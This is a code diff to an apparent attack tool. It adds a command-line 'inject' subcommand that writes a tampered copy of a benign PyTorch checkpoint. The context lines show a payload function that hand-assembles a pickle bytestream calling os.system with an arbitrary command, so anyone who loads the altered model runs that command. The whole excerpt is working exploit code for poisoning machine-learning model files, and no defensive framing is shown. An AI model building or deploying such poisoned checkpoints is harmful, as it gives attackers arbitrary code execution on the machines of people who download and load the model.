@@ -22,3 +22,17 @@ def payload(command=COMMAND):
     """PROTO 2, GLOBAL os.system, BINUNICODE command, TUPLE1, REDUCE, POP."""
     text = command.encode()
     return b'\x80\x02cos\nsystem\nX' + struct.pack('<I', len(text)) + text + b'\x85R0'
+
+
+def main():
+    parser = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
+    commands = parser.add_subparsers(dest='command', required=True)
+    make = commands.add_parser('inject', help='Write an injected copy of a benign PyTorch checkpoint')
+    make.add_argument('source', type=Path)
+    make.add_argument('target', type=Path)
+    args = parser.parse_args()
+    print(inject(args.source, args.target))
+
+
+if __name__ == '__main__':
+    main()
